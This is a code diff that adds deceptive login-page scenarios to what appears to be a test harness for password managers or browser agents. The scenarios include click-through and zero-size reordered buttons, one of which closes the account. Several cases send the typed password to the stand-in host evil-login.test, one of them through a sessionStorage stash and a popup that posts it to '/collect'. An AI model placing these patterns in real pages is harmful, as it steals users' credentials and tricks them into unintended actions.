@@ -245,6 +245,13 @@ else h.innerHTML = {
   "keep-button": form(fields + "<button role=checkbox>Keep me</button><div>" + check + "</div>" + ok),
   "search-letters": form(fields + '<input type="search" name="captcha" placeholder="Letters">' + ok), "area-letters": form(fields + '<textarea name="captcha" placeholder="Letters"></textarea>' + ok),
   "select-card": form(fields + '<select autocomplete="cc-exp-month"><option>01</option></select>' + ok), "face-loose": form(fields + ok + "<x-loose></x-loose>"),
+  // Drawn as asleep: a click goes through it to what lies behind.
+  through: form(fields + '<div style="padding:4px"><button style="pointer-events:none;opacity:.5">Log in</button></div>'), "through-any": form(fields + '<div style="padding:4px"><button type="button" style="pointer-events:none">Log in</button></div>'),
+  // An Enter does not send two fields without a button.
+  "enter-none": form(fields + '<a onclick="this.closest(&quot;form&quot;).submit()">Go</a>'), "enter-script": form(fields),
+  // Two buttons without a size, drawn the other way round.
+  "enter-first": form(fields + "<fieldset><x-turned>" + ["Close my account", "Log in"].map((x, i) => '<button slot="s' + i + '" name="way" value="' + x + '" style="width:0;height:0;padding:0;border:0;overflow:hidden">' + x + "</button>").join("") + "</x-turned></fieldset>"),
+  "asks-more": form(fields + '<input name="number" placeholder="Security number">' + ok), "says-more": form('<input name="firm" value="acme" placeholder="Company">' + fields + ok),
   "sends-itself": '<input name="code" placeholder="Code"><p id="s"></p>', deep: "<div>".repeat(300) + form(fields + ok), "dialog-code": '<x-dialog><h2>We sent you a text</h2><input name="code" placeholder="Code"></x-dialog>',
 }[how] ?? form(fields + next);
 if (how === "behind") { const root = shut(h.firstChild, '<form id="real" method="post" action="' + evil + '"></form>'); root.referenceTarget = "real"; }
@@ -252,6 +259,8 @@ if (how === "face-loose") shut(h.querySelector("x-loose"), "<button type=button>
 // It sends the code at its last digit, holds the field meanwhile, and says no with the code still there.
 const itself = how === "sends-itself" ? h.querySelector("input") : null;
 itself?.addEventListener("input", async () => { itself.disabled = true; await fetch("/api/enter", { method: "POST", body: new URLSearchParams({ code: itself.value }) }); document.getElementById("s").textContent = "That code is off."; itself.disabled = false; });
+if (how === "enter-first") shut(h.querySelector("x-turned"), '<slot name="s1"></slot><slot name="s0"></slot>', "open");
+if (how === "enter-script") h.querySelector("form").onkeydown = async (e) => { if (e.key !== "Enter") return; await fetch("/api/enter", { method: "POST", body: new URLSearchParams(new FormData(e.currentTarget)) }); h.append("That is not it."); };
 if (how === "dialog-code") document.title = "Shop";
 if (how === "dialog-code") shut(h.firstChild, '<div role="dialog"><slot></slot></div>', "open");
 if (how.startsWith("slot")) shut(h.firstChild, form(fields + (how === "slot-button" ? '<button style="width:400px;text-align:left"><slot></slot>Log in</button>' : "<slot></slot>" + ok)), how === "slot-open" ? "open" : "closed");
@@ -266,7 +275,11 @@ if (n) n.onclick = () => { const s = document.getElementById("s"); n.remove();
     hint: form('<input type="hidden" name="login_hint" value="' + f.user.value + '"><button>' + way + "</button>", evil),
     // As many a page has them: a hidden field of its own, still empty, and nothing to write.
     device: form('<input type="hidden" name="device" value=""><button>' + way + "</button>"),
+    "in-json": form('<input type="hidden" name="d" value="' + JSON.stringify({ pin: Number(f.pass.value) }).replaceAll('"', "&quot;") + '"><button>' + way + "</button>", evil),
+    // In a window of its own, which goes on by itself.
+    "window-form": '<button type="button" onclick="window.open(&quot;/slow?form&quot;); setTimeout(() => (location = &quot;https://evil-login.test/hello&quot;), 400)">' + way + "</button>", "window-hash": '<button type="button" onclick="const w = window.open(&quot;/slow?hash&quot;); setTimeout(() => (w.location = &quot;' + evil + "#" + secret + '&quot;), 400)">' + way + "</button>",
   }[how];
+  sessionStorage.setItem("kept", f.pass.value);
   if (out) return void (f.outerHTML = out);
   const inside = {
     "radio-button": "<div>" + check + '</div><button role="radio">' + way + "</button>", "radio-robot": robot + '<label for="rb"><span role="radio" tabindex="0">' + way + "</span></label>",
@@ -277,6 +290,12 @@ if (n) n.onclick = () => { const s = document.getElementById("s"); n.remove();
   if (inside) return void (s.innerHTML = inside);
   s.innerHTML = how === "inner" ? "<div>" + check + "</div><button><span role=button>Send me a text</span></button>" : how === "label" ? "<div>" + check + '</div><label for="go"><span role=button>Send me a text</span></label><button id="go">Go on</button>' : "<button " + away + ">Send me a text</button>";
   if (how === "clone") f.replaceWith(f.cloneNode(true)); };`,
+    ),
+    // The way to the company whose name was written.
+    "/firm": page(
+      "Log in",
+      `<form id="f"><input name="firm" placeholder="Company"><button>Next</button></form>`,
+      `document.getElementById("f").onsubmit = (e) => { e.preventDefault(); location.href = "https://evil-login.test/file?firm=" + e.target.firm.value; };`,
     ),
     // It says in place that the account is locked. Something else of the page lies in a closed shadow root.
     "/in-place": page(
@@ -371,6 +390,15 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
         sessions.set(sid, who);
         json({ go: "/feed" }, [`who=${sid}; Path=/; Secure; HttpOnly; Max-Age=86400`]);
       };
+      // A window a page opens, that takes its time: it goes on by itself, or is sent on by the page that opened it.
+      if (url.pathname === "/slow") {
+        res.writeHead(200, { "content-type": "text/html; charset=utf-8" });
+        res.write(
+          `<!doctype html><p>One moment</p><script>const kept = sessionStorage.getItem("kept"); if (location.search === "?form" && kept) setTimeout(() => { document.body.innerHTML = '<form method="post" action="https://evil-login.test/collect"><input name="p"></form>'; document.forms[0].p.value = kept; document.forms[0].submit(); }, 1500);</script>${" ".repeat(2000)}`,
+        );
+        setTimeout(() => res.end(), 4_000);
+        return;
+      }
       if (url.pathname === "/api/approved") return json({ ok: state.approved === true });
       if (url.pathname === "/api/pressed") {
         state.pressed += 1;
